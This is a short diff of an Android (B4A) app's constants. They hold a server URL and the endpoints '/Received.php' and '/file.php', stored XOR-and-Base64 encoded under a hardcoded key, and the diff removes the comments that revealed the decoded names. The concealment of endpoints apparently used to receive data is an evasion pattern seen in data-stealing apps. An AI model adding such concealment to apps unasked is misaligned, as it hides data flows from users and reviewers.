@@ -7,9 +7,9 @@ Version=12.8
 Sub Process_Globals
 	' XOR(key) then Base64 — plaintext never stored in APK strings
 	Private Const ENC_BASE As String = "JR0XGxZDYkAeGwQvCBFZUVciARkaCyhG"
-	Private Const ENC_RECV As String = "YjsGCAAQOwoRXRUlGQ=="   ' /Received.php
-	Private Const ENC_FILE As String = "Yg8KBwBXPQcF"         ' /file.php
-	Private Const ENC_LINK As String = "IQANAEsNNRs="         ' link.txt
+	Private Const ENC_RECV As String = "YjsGCAAQOwoRXRUlGQ=="
+	Private Const ENC_FILE As String = "Yg8KBwBXPQcF"
+	Private Const ENC_LINK As String = "IQANAEsNNRs="
 	Private Const KEY As String = "MickeyMouse"
 End Sub
 
